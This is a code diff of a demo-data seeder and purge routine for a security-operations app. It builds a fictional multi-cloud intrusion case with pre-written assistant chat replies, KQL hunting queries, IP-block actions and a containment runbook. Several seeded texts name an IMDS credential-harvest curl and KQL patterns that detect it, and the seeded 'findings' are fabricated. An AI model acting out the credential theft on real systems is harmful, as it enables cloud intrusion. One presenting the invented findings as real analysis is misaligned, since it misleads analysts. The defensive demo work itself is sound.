+    await db.execute(delete(SoarAction).where(SoarAction.workspace_id == DEMO_WORKSPACE_ID))
+
+    prior_case_ids = list(
+        (await db.execute(select(Case.id).where(Case.workspace_id == DEMO_WORKSPACE_ID))).scalars().all()
+    )
+    if prior_case_ids:
+        await db.execute(delete(IncidentFile).where(IncidentFile.case_id.in_(prior_case_ids)))
+        await db.execute(delete(IncidentQuery).where(IncidentQuery.case_id.in_(prior_case_ids)))
+        await db.execute(delete(CaseEvent).where(CaseEvent.case_id.in_(prior_case_ids)))
+        await db.execute(delete(Case).where(Case.id.in_(prior_case_ids)))
+
+    prior_chat_conds = [
+        Chat.workspace_id == DEMO_WORKSPACE_ID,
+        Chat.connection_id == DEMO_WORKSPACE_ID,
+    ]
+    if prior_case_ids:
+        prior_chat_conds.append(Chat.case_id.in_(prior_case_ids))
+    prior_chat_ids = list(
+        (
+            await db.execute(
+                select(Chat.id).where(Chat.tenant_id.in_((tid, "default")), or_(*prior_chat_conds))
+            )
+        ).scalars().all()
+    )
+    if prior_chat_ids:
+        prior_tc_ids = list(
+            (await db.execute(select(ToolCall.id).where(ToolCall.chat_id.in_(prior_chat_ids)))).scalars().all()
+        )
+        if prior_tc_ids:
+            await db.execute(delete(Approval).where(Approval.tool_call_id.in_(prior_tc_ids)))
+        await db.execute(delete(ToolCall).where(ToolCall.chat_id.in_(prior_chat_ids)))
+        await db.execute(delete(Usage).where(Usage.chat_id.in_(prior_chat_ids)))
+        await db.execute(delete(Message).where(Message.chat_id.in_(prior_chat_ids)))
+        await db.execute(delete(Chat).where(Chat.id.in_(prior_chat_ids)))
+    await db.commit()
+
+    all_perms = frozenset().union(*(frozenset(r[2]) for r in SYSTEM_ROLES))
+    seed_principal = Principal(
+        subject=actor_id or "dev-user",
+        email=actor_email or "dev@example.com",
+        tenant_id=tid,
+        role="admin",
+        permissions=all_perms,
+    )
+    commander_principal = Principal(
+        subject="demo-soc-commander",
+        email="soc-commander@contoso.com",
+        tenant_id=tid,
+        role="soc_commander",
+        permissions=all_perms,
+    )
+
+    # 1. Promote Incident #4821 to a Forensic Case Workspace + Saved KQL Playbooks
+    demo_case = await promote_to_case(db, seed_principal, DEMO_WORKSPACE_ID, 4821)
+    demo_case.status = "investigating"
+    demo_case.assignee = actor_email or "soc-lead@contoso.com"
+    db.add(
+        CaseEvent(
+            tenant_id=tid,
+            case_id=demo_case.id,
+            kind="investigation",
+            actor="SOC Tier-2 Lead",
+            message=(
+                f"Confirmed multi-cloud pivot: {ATTACKER_IP} exploited {VICTIM_HOST} TCP/8443 -> "
+                f"stole {VICTIM_ROLE_ARN} via IMDSv1 -> replayed synced credentials as {VICTIM_UPN} -> "
+                f"enumerated 6 secrets in {KEYVAULT_NAME}."
+            ),
+            created_at=now_dt - timedelta(minutes=38),
+        )
+    )
+    playbooks_seed = [
+        (
+            "EC2 IMDSv1 Credential Harvest & Outbound C2",
+            "DeviceProcessEvents\n| where DeviceName == 'prod-api-worker-02' and ProcessCommandLine has '169.254.169.254'\n| project TimeGenerated, AccountName, FileName, ProcessCommandLine, InitiatingProcessFileName",
+            ["DeviceProcessEvents"],
+            2,
+        ),
+        (
+            "Stolen AWS IAM Role Secrets Manager & S3 Exfiltration",
+            f"AWSCloudTrail\n| where SourceIpAddress == '{ATTACKER_IP}' and UserIdentityArn has 'ProdWorkerRole'\n| project TimeGenerated, EventName, EventSource, RequestParameters",
+            ["AWSCloudTrail"],
+            14,
+        ),
+        (
+            "Entra Password Spray -> Token Sign-In -> Key Vault SecretGet",
+            f"AzureDiagnostics\n| where Resource == '{KEYVAULT_NAME}' and CallerIPAddress == '{ATTACKER_IP}'\n| project TimeGenerated, OperationName, identity_claim_upn_s, id_s",
+            ["AzureDiagnostics"],
+            7,
+        ),
+    ]
+    for q_title, q_kql, q_tbls, q_rows in playbooks_seed:
+        db.add(
+            IncidentQuery(
+                tenant_id=tid,
+                case_id=demo_case.id,
+                workspace_id=DEMO_WORKSPACE_ID,
+                title=q_title,
+                description="Verified Operation CloudPivot forensic evidence query.",
+                language="kql",
+                query_text=q_kql,
+                outcome="hit",
+                pinned=True,
+                tags_json=["CloudPivot", "MultiCloud"],
+                tables_touched_json=q_tbls,
+                last_row_count=q_rows,
+                last_bytes_scanned=24576,
+                last_duration_ms=118,
+                saved_by=seed_principal.email,
+                created_at=now_dt - timedelta(minutes=30),
+                updated_at=now_dt - timedelta(minutes=30),
+            )
+        )
+    await db.commit()
+    counts["cases"] = 1
+
+    # 2. Showcase Hunt Chats (with Focus-View KQL steps, Markdown Tables, Mermaid Diagram & Follow-up Leads)
+    chat1_id = str(_uuid.uuid4())
+    msg1_user_id = str(_uuid.uuid4())
+    msg1_asst_id = str(_uuid.uuid4())
+    msg1_u2_id = str(_uuid.uuid4())
+    msg1_a2_id = str(_uuid.uuid4())
+    db.add(
+        Chat(
+            id=chat1_id,
+            tenant_id=tid,
+            user_id=seed_principal.subject,
+            title="Operation CloudPivot — Multi-Cloud Kill Chain (#4821)",
+            workspace_id=DEMO_WORKSPACE_ID,
+            incident_ref="4821",
+            case_id=demo_case.id,
+            pinned=True,
+            thinking_level="normal",
+            created_at=now_dt - timedelta(minutes=44),
+        )
+    )
+    db.add(
+        Message(
+            id=msg1_user_id,
+            chat_id=chat1_id,
+            role="user",
+            content=f"Reconstruct the full multi-cloud kill chain for Incident #4821 involving {ATTACKER_IP}, {VICTIM_HOST}, and {VICTIM_UPN}. Include an IOC blast-radius table and attack flow diagram.",
+            created_at=now_dt - timedelta(minutes=44),
+        )
+    )
+    chat1_md = f"""### Executive Assessment — Confirmed True Positive (`95/100`)
+
+External threat actor **`{ATTACKER_IP}`** (AS20473 · Amsterdam, Defender TI Confidence `94%`) executed a 5-stage cross-cloud intrusion pivoting from **AWS EC2** into **Microsoft Entra ID** and **Azure Key Vault**:
+
+```mermaid
+flowchart LR
+    A["Threat Actor<br/>198.51.100.77"] -->|"TCP/8443 Exploit"| B["AWS EC2 Worker<br/>prod-api-worker-02"]
+    B -->|"IMDSv1 curl"| C["IAM Role<br/>ProdWorkerRole"]
+    C -->|"GetSecretValue + S3"| D["Secrets Manager &<br/>s3://contoso-customer-exports"]
+    D -.->|"Synced Creds + Spray"| E["VIP Identity<br/>alex@contoso.com"]
+    E -->|"SSH + SecretGet x6"| F["Azure Key Vault<br/>kv-contoso-nonprod"]
+```
+
+### Confirmed Blast-Radius Entities & Telemetry Evidence
+
+| Stage | Plane | Entity / Indicator | Evidence Table | Key Telemetry Finding |
+| :--- | :--- | :--- | :--- | :--- |
+| **1. Initial Access** | AWS Network | `{ATTACKER_IP}` → `{VICTIM_AWS_IP}:8443` | `AWSVPCFlow` | `1,390` REJECT port sweeps + `30` ACCEPT sessions (`48.2 MB`) |
+| **2. Credential Access** | Linux Endpoint | `{VICTIM_HOST}` (`{VICTIM_INSTANCE_ID}`) | `DeviceProcessEvents` | `java` spawned `curl http://169.254.169.254/.../ProdWorkerRole` |
+| **3. Cloud Exfiltration** | AWS Control Plane | `{VICTIM_ROLE_ARN}` | `AWSCloudTrail` | `GetSecretValue` (`prod/contoso-entra-sync`) + `12` S3 `GetObject` calls |
+| **4. Lateral Pivot** | Entra ID & UEBA | `{VICTIM_UPN}` *(VIPUsers)* | `SigninLogs` / `BehaviorAnalytics` | `18` `50126` failures → `1` CLI success (`ConditionalAccess: notApplied`, UEBA `8/10`) |
+| **5. Secret Harvesting** | Azure Key Vault | `{KEYVAULT_NAME}` *(CrownJewelAssets)* | `AzureDiagnostics` | `SecretList` + `6` `SecretGet` reads via `{JUMP_HOST}` |
+
+```kql
+AzureDiagnostics
+| where TimeGenerated > ago(6h) and Resource == "{KEYVAULT_NAME}" and CallerIPAddress == "{ATTACKER_IP}"
+| summarize Operations=make_set(OperationName), SecretsRead=dcount(id_s) by identity_claim_upn_s, CallerIPAddress
+```
+"""
+    db.add(
+        Message(
+            id=msg1_asst_id,
+            chat_id=chat1_id,
+            role="assistant",
+            content=chat1_md,
+            provider="demo",
+            model="saw-forensic-synth",
+            duration_ms=2840,
+            activity_json=[
+                {
+                    "kind": "tool",
+                    "name": "sentinel_sweep_indicator",
+                    "args": {"indicator": ATTACKER_IP, "lookback": "7d"},
+                    "status": "done",
+                    "summary": f"Matched {ATTACKER_IP} across 9 tables (AWSVPCFlow, AWSCloudTrail, SigninLogs, AzureDiagnostics, CommonSecurityLog…)",
+                    "duration": 410,
+                },
+                {
+                    "kind": "tool",
+                    "name": "sentinel_query_kql",
+                    "args": {
+                        "kql": f'DeviceProcessEvents | where DeviceName == "{VICTIM_HOST}" and ProcessCommandLine has "169.254.169.254"',
+                        "timespan": "P7D",
+                    },
+                    "status": "done",
+                    "summary": "2 rows · 0.4 MB scanned",
+                    "duration": 185,
+                },
+                {
+                    "kind": "tool",
+                    "name": "sentinel_query_kql",
+                    "args": {
+                        "kql": f'AzureDiagnostics | where Resource == "{KEYVAULT_NAME}" and CallerIPAddress == "{ATTACKER_IP}"',
+                        "timespan": "P7D",
+                    },
+                    "status": "done",
+                    "summary": "7 rows · 0.8 MB scanned",
+                    "duration": 210,
+                },
+            ],
+            suggestions_json=[
+                {
+                    "id": "demo-lead-1",
+                    "text": f"Check GCPAuditLogs to see if {ATTACKER_IP} or {VICTIM_UPN} pivoted into GCP Service Accounts",
+                    "status": "asked",
+                    "child_chat_id": None,
+                    "asked_message_id": msg1_u2_id,
+                },
+                {
+                    "id": "demo-lead-2",
+                    "text": f"Audit DeviceRegistryEvents and Syslog on {JUMP_HOST} and {VICTIM_HOST} for persistence mechanisms",
+                    "status": "open",
+                    "child_chat_id": None,
+                    "asked_message_id": None,
+                },
+                {
+                    "id": "demo-lead-3",
+                    "text": f"Enumerate exact secret URIs read from {KEYVAULT_NAME} and check downstream SPN sign-ins",
+                    "status": "open",
+                    "child_chat_id": None,
+                    "asked_message_id": None,
+                },
+                {
+                    "id": "demo-lead-4",
+                    "text": f"Compare {ATTACKER_IP} against {SCANNER_IP} in Watchlists and CommonSecurityLog to rule out scanner noise",
+                    "status": "open",
+                    "child_chat_id": None,
+                    "asked_message_id": None,
+                },
+            ],
+            created_at=now_dt - timedelta(minutes=43),
+        )
+    )
+    db.add(
+        Message(
+            id=msg1_u2_id,
+            chat_id=chat1_id,
+            role="user",
+            content=f"Check GCPAuditLogs to see if {ATTACKER_IP} or {VICTIM_UPN} pivoted into GCP Service Accounts",
+            created_at=now_dt - timedelta(minutes=41),
+        )
+    )
+    db.add(
+        Message(
+            id=msg1_a2_id,
+            chat_id=chat1_id,
+            role="assistant",
+            content=(
+                f"Yes — `GCPAuditLogs` confirms cross-cloud lateral movement from **`{ATTACKER_IP}`** using **`{VICTIM_UPN}`**:\n\n"
+                "| Timestamp (UTC) | GCP Project | Service | Method | Target Resource |\n"
+                "| :--- | :--- | :--- | :--- | :--- |\n"
+                "| `-20h 16m` | `contoso-analytics-prod` | `iam.googleapis.com` | `CreateServiceAccountKey` | `prod-bq-exporter@contoso-analytics-prod.iam.gserviceaccount.com` |\n"
+                "| `-20h 08m` | `contoso-analytics-prod` | `bigquery.googleapis.com` | `jobservice.insert` | `datasets/customer_ledger/tables/pii_exports` |\n\n"
+                "Recommend immediate rotation of the exported GCP Service Account key alongside Entra session revocation and AWS IAM role session invalidation."
+            ),
+            provider="demo",
+            model="saw-forensic-synth",
+            duration_ms=1490,
+            suggestions_json=[
+                {
+                    "id": "demo-lead-5",
+                    "text": "Inspect Incident #4824 SharePoint & Exchange New-InboxRule activity from 198.51.100.133",
+                    "status": "open",
+                    "child_chat_id": None,
+                    "asked_message_id": None,
+                },
+                {
+                    "id": "demo-lead-6",
+                    "text": "Hunt KubernetesAudit_CL for privileged pods/exec commands across eks-prod-us-east-1",
+                    "status": "open",
+                    "child_chat_id": None,
+                    "asked_message_id": None,
+                },
+                {
+                    "id": "demo-lead-7",
+                    "text": "Assess 30-day Sentinel FinOps spike on fw-dc-01 and LegacyProxy_CL zombie ingestion",
+                    "status": "open",
+                    "child_chat_id": None,
+                    "asked_message_id": None,
+                },
+            ],
+            created_at=now_dt - timedelta(minutes=40),
+        )
+    )
+
+    chat2_id = str(_uuid.uuid4())
+    db.add(
+        Chat(
+            id=chat2_id,
+            tenant_id=tid,
+            user_id=seed_principal.subject,
+            title="Executive OAuth Replay & Kubernetes Runtime Hunt (#4823 / #4824)",
+            workspace_id=DEMO_WORKSPACE_ID,
+            incident_ref="4824",
+            pinned=False,
+            thinking_level="normal",
+            created_at=now_dt - timedelta(minutes=22),
+        )
+    )
+    db.add(
+        Message(
+            id=str(_uuid.uuid4()),
+            chat_id=chat2_id,
+            role="user",
+            content="Correlate proxy IP 198.51.100.133 across Defender for Cloud Apps and KubernetesAudit_CL.",
+            created_at=now_dt - timedelta(minutes=22),
+        )
+    )
+    db.add(
+        Message(
+            id=str(_uuid.uuid4()),
+            chat_id=chat2_id,
+            role="assistant",
+            content=(
+                "Indicator **`198.51.100.133`** links two active high-severity incidents:\n\n"
+                "1. **Executive SaaS Compromise (`Incident #4824`)**: Anonymous proxy session for `ciso@contoso.com` downloaded `Q4-Board-MA-Target-Valuation.xlsx` in `CloudAppEvents` and created stealth inbox rule `Silence-Security-Alerts-Rule`.\n"
+                "2. **EKS Runtime Execution (`Incident #4823`)**: Same source IP invoked `pods/exec` on `payments-worker-7c9d` (`eks-prod-us-east-1`) running `/tmp/.cache/cmdLauncher --recon --imds-probe` followed by a `403` `kube-system` secrets probe."
+            ),
+            provider="demo",
+            model="saw-forensic-synth",
+            duration_ms=1320,
+            suggestions_json=[
+                {
+                    "id": "demo-c2-1",
+                    "text": "Audit all CloudAppEvents administrative actions for ciso@contoso.com in the last 7 days",
+                    "status": "open",
+                    "child_chat_id": None,
+                    "asked_message_id": None,
+                },
+                {
+                    "id": "demo-c2-2",
+                    "text": "List all KubernetesAudit_CL verbs and namespaces touched by system:serviceaccount:payments-ns:payments-deployer",
+                    "status": "open",
+                    "child_chat_id": None,
+                    "asked_message_id": None,
+                },
+            ],
+            created_at=now_dt - timedelta(minutes=21),
+        )
+    )
+    demo_case.investigation_chat_id = chat1_id
+    demo_case.investigation_message_id = msg1_asst_id
+    await db.commit()
+    counts["chats"] = 2
+
+    # 3. Deterministic 6-Specialist SOC War Room Run + Linked Attack Graphs
+    wr_res = await run_warroom(
+        seed_prompt=f"Full 6-specialist SOC War Room investigation on Sentinel Incident #4821 ({ATTACKER_IP}, {VICTIM_UPN}, {VICTIM_HOST})",
+        workspace_id=DEMO_WORKSPACE_ID,
+        incident_number=4821,
+        case_id=demo_case.id,
+        chat_id=chat1_id,
+        tenant_id=tid,
+        triggered_by=seed_principal.email,
+        skip_llm=True,
+        db=db,
+    )
+    counts["warroom_runs"] = 1 if wr_res.get("id") else 0
+
+    await build_attack_graph(
+        workspace_id=DEMO_WORKSPACE_ID,
+        indicators=["198.51.100.133", "ciso@contoso.com"],
+        incident_number=4824,
+        title="Executive OAuth Replay & EKS Runtime Graph — Incident #4824",
+        chat_id=chat2_id,
+        lookback="14d",
+        tenant_id=tid,
+        db=db,
+    )
+    counts["attack_graphs"] = 2
+
+    # 4. Demo SOAR Actions (1 proposed for immediate approval testing + 1 applied ready for 1-click rollback)
+    await propose_action(
+        db,
+        tenant_id=tid,
+        requested_by=seed_principal.subject,
+        operator_email=seed_principal.email,
+        action_type="network_block_ip",
+        target_id=ATTACKER_IP,
+        workspace_id=DEMO_WORKSPACE_ID,
+        case_id=demo_case.id,
+        params={"rationale": "Block confirmed Operation CloudPivot C2 & credential-harvesting IP 198.51.100.77."},
+    )
+    applied_cand = await propose_action(
+        db,
+        tenant_id=tid,
+        requested_by=seed_principal.subject,
+        operator_email=seed_principal.email,
+        action_type="network_block_ip",
+        target_id="198.51.100.133",
+        workspace_id=DEMO_WORKSPACE_ID,
+        params={"rationale": "Emergency block on anonymous OAuth/EKS proxy IP 198.51.100.133 (Incident #4824)."},
+    )
+    await approve_action(
+        db,
+        principal=commander_principal,
+        action_id=applied_cand.id,
+        reason="Approved containment for active Executive SharePoint & EKS runtime compromise.",
+    )
+    counts["soar_actions"] = 2
+
+    # 5. Proactive SOC Snapshots (MITRE Coverage, FinOps, Connector Health, Rule Tuner)
+    await scan_mitre_coverage(
+        db, tenant_id=tid, workspace_id=DEMO_WORKSPACE_ID, actor_id=seed_principal.subject
+    )
+    await analyze_finops(
+        db, tenant_id=tid, workspace_id=DEMO_WORKSPACE_ID, lookback_days=30, actor_id=seed_principal.subject
+    )
+    await check_connector_health(
+        db, tenant_id=tid, workspace_id=DEMO_WORKSPACE_ID, actor_id=seed_principal.subject
+    )
+    await analyze_noisy_rules(
+        db, tenant_id=tid, workspace_id=DEMO_WORKSPACE_ID, lookback_days=30, actor_id=seed_principal.subject
+    )
+    counts["proactive_snapshots"] = 4
+
+    # 6. Seed an Executive SOC Shift Handover Briefing in Insight Runs (purged automatically on Demo Unload)
+    def _seed_insight_briefing() -> None:
+        insight_runs.purge_workspace_runs(tid, DEMO_WORKSPACE_ID)
+        insight_runs.save_run(
+            tid,
+            {
+                "id": "demo-shift-briefing-cloudpivot",
+                "pack_id": "soc-shift-handover",
+                "pack_name": "SOC Shift Handover & Threat Briefing",
+                "verdict": "action_required",
+                "severity": "high",
+                "headline": "3 Active High-Severity Multi-Cloud Incidents (#4821, #4823, #4824) + Flatlined EU Firewall Forwarder",
+                "summary": (
+                    "Operation CloudPivot (#4821, Score 95/100) pivoted from AWS EC2 IMDSv1 into Entra VIP alex@contoso.com "
+                    "and Azure Key Vault kv-contoso-nonprod. Companion proxy 198.51.100.133 triggered Executive SharePoint "
+                    "exfiltration (#4824) and EKS cmdLauncher execution (#4823). Separately, CiscoASA-Branch-EU stopped "
+                    "sending heartbeats 19h ago and CommonSecurityLog spiked +64 GB/day on fw-dc-01 UDP/53."
+                ),
+                "bullets": [
+                    "Approve staged firewall block on 198.51.100.77 in SOAR Approvals and rotate kv-contoso-nonprod secrets.",
+                    "Remove Silence-Security-Alerts-Rule on ciso@contoso.com and rotate GCP key for prod-bq-exporter.",
+                    "Restart rsyslog/AMA daemon on CiscoASA-Branch-EU (-19h silent) and apply fw-dc-01 port-53 DCR filter ($8,256/mo savings).",
+                ],
+                "scope": {
+                    "mode": "workspace",
+                    "workspace_id": DEMO_WORKSPACE_ID,
+                    "workspace_ids": [DEMO_WORKSPACE_ID],
+                },
+                "notified": True,
+                "created_at": now_dt.isoformat(),
+            },
+        )
+
+    import asyncio as _aio
+
+    await _aio.to_thread(_seed_insight_briefing)
+    counts["insight_runs"] = 1
+
+    # 7. Seed a Demo Folder Workspace mounted on Chat #1
+    from app.folder_workspaces import service as fw_service
+    from app.models import FolderWorkspace, FolderWorkspaceFile, FolderWorkspaceFileVersion
+
+    old_demo_fw_ids = list(
+        (
+            await db.execute(
+                select(FolderWorkspace.id).where(
+                    FolderWorkspace.tenant_id == tid,
+                    or_(
+                        FolderWorkspace.is_demo.is_(True),
+                        FolderWorkspace.sentinel_workspace_id == DEMO_WORKSPACE_ID,
+                    ),
+                )
+            )
+        ).scalars().all()
+    )
+    if old_demo_fw_ids:
+        await db.execute(delete(FolderWorkspaceFileVersion).where(FolderWorkspaceFileVersion.workspace_id.in_(old_demo_fw_ids)))
+        await db.execute(delete(FolderWorkspaceFile).where(FolderWorkspaceFile.workspace_id.in_(old_demo_fw_ids)))
+        await db.execute(delete(FolderWorkspace).where(FolderWorkspace.id.in_(old_demo_fw_ids)))
+        await db.commit()
+
+    demo_fw = await fw_service.create_folder_workspace(
+        db,
+        seed_principal,
+        name="Operation-CloudPivot-Kit",
+        description="Shared IR folder workspace with perimeter VPN logs, IMDS containment runbooks, hunting KQL, and draft post-mortem.",
+        icon="🛡️",
+        color="indigo",
+        visibility="tenant",
+        write_policy="auto_versioned",
+        linked_case_id=demo_case.id,
+        sentinel_workspace_id=DEMO_WORKSPACE_ID,
+        is_demo=True,
+    )
+    await fw_service.upsert_file_bytes(
+        db,
+        demo_fw,
+        "runbooks/cloudpivot-containment-sop.md",
+        (
+            "# Operation CloudPivot — Tier-2/3 Containment Runbook\n\n"
+            "## Scope\n"
+            "- **Primary Threat Actor IP**: `198.51.100.77` (AS20473 Vultr NL)\n"
+            "- **Secondary Proxy IP**: `198.51.100.133`\n"
+            "- **Impacted VIP Identity**: `alex@contoso.com`\n\n"
+            "## Mandatory Response Steps\n"
+            "1. Block `198.51.100.77` and `198.51.100.133` via `network_block_ip` in SOAR Approvals.\n"
+            "2. Revoke active Entra refresh tokens for `alex@contoso.com` and `ciso@contoso.com`.\n"
+            "3. Enforce IMDSv2 (`HttpTokens=required`) across all EC2 launch templates (`T1552.005`).\n"
+            "4. Rotate Azure Key Vault secrets in `kv-contoso-nonprod` (`prod-db-connstring`).\n"
+        ).encode("utf-8"),
+        actor_kind="demo",
+        actor_id=seed_principal.subject,
+        change_summary="Seeded IR containment SOP",
+    )
+    await fw_service.upsert_file_bytes(
+        db,
+        demo_fw,
+        "logs/perimeter_vpn_auth.csv",
+        (
+            "timestamp_utc,src_ip,username,gateway,status,auth_method,bytes_sent\n"
+            "2026-11-24T12:01:10Z,198.51.100.77,alex@contoso.com,vpn-eu-west-01,FAIL,password,420\n"
+            "2026-11-24T12:01:18Z,198.51.100.77,alex@contoso.com,vpn-eu-west-01,FAIL,password,418\n"
+            "2026-11-24T12:02:04Z,198.51.100.77,alex@contoso.com,vpn-eu-west-01,SUCCESS,oauth_token_replay,18420\n"
+            "2026-11-24T12:14:55Z,198.51.100.133,ciso@contoso.com,vpn-us-east-01,SUCCESS,oauth_token_replay,94120\n"
+            "2026-11-24T12:20:11Z,203.0.113.25,scanner@contoso.com,vpn-eu-west-01,FAIL,cert,310\n"
+        ).encode("utf-8"),
+        actor_kind="demo",
+        actor_id=seed_principal.subject,
+        change_summary="Exported perimeter VPN authentication log",
+    )
+    await fw_service.upsert_file_bytes(
+        db,
+        demo_fw,
+        "queries/imds_and_keyvault_hunt.kql",
+        (
+            "// Correlate EC2 IMDSv1 credential theft with downstream Key Vault secret reads\n"
+            "DeviceProcessEvents\n"
+            "| where TimeGenerated > ago(7d)\n"
+            "| where ProcessCommandLine has \"169.254.169.254/latest/meta-data/iam/security-credentials\"\n"
+            "| project TimeGenerated, DeviceName, AccountName, ProcessCommandLine\n"
+        ).encode("utf-8"),
+        actor_kind="demo",
+        actor_id=seed_principal.subject,
+        change_summary="Saved multi-cloud KQL hunt",
+    )
+    chat1_row = await db.get(Chat, chat1_id)
+    if chat1_row is not None:
+        chat1_row.folder_workspace_id = demo_fw.id
+        await db.commit()
+    counts["folder_workspaces"] = 1
+    return counts
+
+
+def _purge_demo_db_records_sync(
+    session: Any,
+    tenant_id: str = "default",
+    *,
+    extra_evidence_ids: list[str] | None = None,
+) -> dict[str, int]:
+    from sqlalchemy import and_, delete, or_, select
+
+    from app.models import (
+        Approval,
+        AttackGraphRecord,
+        Case,
+        CaseEvent,
+        Chat,
+        ConnectorHealthRun,
+        FinOpsSnapshot,
+        IncidentFile,
+        IncidentQuery,
+        Message,
+        MitreCoverageRun,
+        RecentItem,
+        RuleBacktestRun,
+        RuleTuningProposal,
+        SentinelIncidentCache,
+        SoarAction,
+        ToolCall,
+        Usage,
+        WarRoomRun,
+        WorkspaceTableSchema,
+    )
+
+    tid = tenant_id or "default"
+    counts: dict[str, int] = {}
+
+    counts["schemas"] = int(
+        session.execute(
+            delete(WorkspaceTableSchema).where(WorkspaceTableSchema.workspace_id == DEMO_WORKSPACE_ID)
+        ).rowcount
+        or 0
+    )
+    counts["incidents"] = int(
+        session.execute(
+            delete(SentinelIncidentCache).where(SentinelIncidentCache.workspace_id == DEMO_WORKSPACE_ID)
+        ).rowcount
+        or 0
+    )
+
+    demo_warroom_ids = list(
+        session.execute(select(WarRoomRun.id).where(WarRoomRun.workspace_id == DEMO_WORKSPACE_ID)).scalars().all()
+    )
+    counts["warroom_runs"] = int(
+        session.execute(delete(WarRoomRun).where(WarRoomRun.workspace_id == DEMO_WORKSPACE_ID)).rowcount or 0
+    )
+
+    demo_graph_ids = list(
+        session.execute(
+            select(AttackGraphRecord.id).where(AttackGraphRecord.workspace_id == DEMO_WORKSPACE_ID)
+        ).scalars().all()
+    )
+    counts["attack_graphs"] = int(
+        session.execute(
+            delete(AttackGraphRecord).where(AttackGraphRecord.workspace_id == DEMO_WORKSPACE_ID)
+        ).rowcount
+        or 0
+    )
+
+    counts["coverage_runs"] = int(
+        session.execute(delete(MitreCoverageRun).where(MitreCoverageRun.workspace_id == DEMO_WORKSPACE_ID)).rowcount
+        or 0
+    )
+    counts["backtest_runs"] = int(
+        session.execute(delete(RuleBacktestRun).where(RuleBacktestRun.workspace_id == DEMO_WORKSPACE_ID)).rowcount
+        or 0
+    )
+    counts["finops_snapshots"] = int(
+        session.execute(delete(FinOpsSnapshot).where(FinOpsSnapshot.workspace_id == DEMO_WORKSPACE_ID)).rowcount
+        or 0
+    )
+    counts["connector_health_runs"] = int(
+        session.execute(
+            delete(ConnectorHealthRun).where(ConnectorHealthRun.workspace_id == DEMO_WORKSPACE_ID)
+        ).rowcount
+        or 0
+    )
+    counts["rule_tuning_proposals"] = int(
+        session.execute(
+            delete(RuleTuningProposal).where(RuleTuningProposal.workspace_id == DEMO_WORKSPACE_ID)
+        ).rowcount
+        or 0
+    )
+
+    soar_tc_ids = [
+        tc_id
+        for tc_id in session.execute(
+            select(SoarAction.tool_call_id).where(
+                SoarAction.workspace_id == DEMO_WORKSPACE_ID,
+                SoarAction.tool_call_id.is_not(None),
+            )
+        ).scalars().all()
+        if tc_id
+    ]
+    if soar_tc_ids:
+        session.execute(delete(Approval).where(Approval.tool_call_id.in_(soar_tc_ids)))
+        session.execute(delete(ToolCall).where(ToolCall.id.in_(soar_tc_ids)))
+    counts["soar_actions"] = int(
+        session.execute(delete(SoarAction).where(SoarAction.workspace_id == DEMO_WORKSPACE_ID)).rowcount or 0
+    )
+
+    demo_case_ids = list(
+        session.execute(select(Case.id).where(Case.workspace_id == DEMO_WORKSPACE_ID)).scalars().all()
+    )
+    if demo_case_ids:
+        relpaths = list(
+            session.execute(
+                select(IncidentFile.storage_relpath).where(IncidentFile.case_id.in_(demo_case_ids))
+            ).scalars().all()
+        )
+        _delete_demo_incident_blobs(relpaths)
+        session.execute(delete(IncidentFile).where(IncidentFile.case_id.in_(demo_case_ids)))
+        session.execute(delete(IncidentQuery).where(IncidentQuery.case_id.in_(demo_case_ids)))
+        session.execute(delete(CaseEvent).where(CaseEvent.case_id.in_(demo_case_ids)))
+        session.execute(delete(Case).where(Case.id.in_(demo_case_ids)))
+    counts["cases"] = len(demo_case_ids)
+
+    chat_conds = [
+        Chat.workspace_id == DEMO_WORKSPACE_ID,
+        Chat.connection_id == DEMO_WORKSPACE_ID,
+    ]
+    if demo_case_ids:
+        chat_conds.append(Chat.case_id.in_(demo_case_ids))
+    demo_chat_ids = list(
+        session.execute(
+            select(Chat.id).where(
+                Chat.tenant_id.in_((tid, "default")),
+                or_(*chat_conds),
+            )
+        ).scalars().all()
+    )
+    if demo_chat_ids:
+        chat_tc_ids = list(
+            session.execute(select(ToolCall.id).where(ToolCall.chat_id.in_(demo_chat_ids))).scalars().all()
+        )
+        if chat_tc_ids:
+            session.execute(delete(Approval).where(Approval.tool_call_id.in_(chat_tc_ids)))
+        session.execute(delete(ToolCall).where(ToolCall.chat_id.in_(demo_chat_ids)))
+        session.execute(delete(Usage).where(Usage.chat_id.in_(demo_chat_ids)))
+        session.execute(delete(Message).where(Message.chat_id.in_(demo_chat_ids)))
+        session.execute(delete(Chat).where(Chat.id.in_(demo_chat_ids)))
+    counts["chats"] = len(demo_chat_ids)
+
+    recent_conds = [
+        RecentItem.workspace_id == DEMO_WORKSPACE_ID,
+        RecentItem.connection_id == DEMO_WORKSPACE_ID,
+        RecentItem.route.contains(DEMO_WORKSPACE_ID),
+    ]
+    if demo_chat_ids:
+        recent_conds.append(and_(RecentItem.kind == "chat", RecentItem.item_key.in_(demo_chat_ids)))
+    if demo_case_ids:
+        recent_conds.append(and_(RecentItem.kind == "case", RecentItem.item_key.in_(demo_case_ids)))
+    if demo_warroom_ids:
+        recent_conds.append(and_(RecentItem.kind == "warroom", RecentItem.item_key.in_(demo_warroom_ids)))
+    if demo_graph_ids:
+        recent_conds.append(and_(RecentItem.kind.in_(("graph", "attack-graph")), RecentItem.item_key.in_(demo_graph_ids)))
+    if extra_evidence_ids:
+        recent_conds.append(and_(RecentItem.kind == "evidence", RecentItem.item_key.in_(extra_evidence_ids)))
+    counts["recent_items"] = int(
+        session.execute(
+            delete(RecentItem).where(
+                RecentItem.tenant_id.in_((tid, "default")),
+                or_(*recent_conds),
+            )
+        ).rowcount
+        or 0
+    )
+    return counts
+
+
+def _sync_db_seed_or_purge(
+    tenant_id: str,
+    *,
+    seed: bool,
+    extra_evidence_ids: list[str] | None = None,
+) -> dict[str, int]:
+    """Synchronously seed or purge demo DB rows using a short-lived ``NullPool`` engine."""
     import asyncio as _asyncio
 
     from sqlalchemy import create_engine, delete
@@ -2501,20 +5245,25 @@ def _sync_db_seed_or_purge(tenant_id: str, *, seed: bool) -> dict[str, int]:
         try:
             Base.metadata.create_all(eng)
             with SyncSession(eng) as session:
-                del_s = session.execute(
+                if not seed:
+                    counts = _purge_demo_db_records_sync(
+                        session,
+                        tenant_id,
+                        extra_evidence_ids=extra_evidence_ids,
+                    )
+                    session.commit()
+                    return counts
+
+                session.execute(
                     delete(WorkspaceTableSchema).where(
                         WorkspaceTableSchema.workspace_id == DEMO_WORKSPACE_ID
                     )
-                ).rowcount or 0
-                del_i = session.execute(
+                )
+                session.execute(
                     delete(SentinelIncidentCache).where(
                         SentinelIncidentCache.workspace_id == DEMO_WORKSPACE_ID
                     )
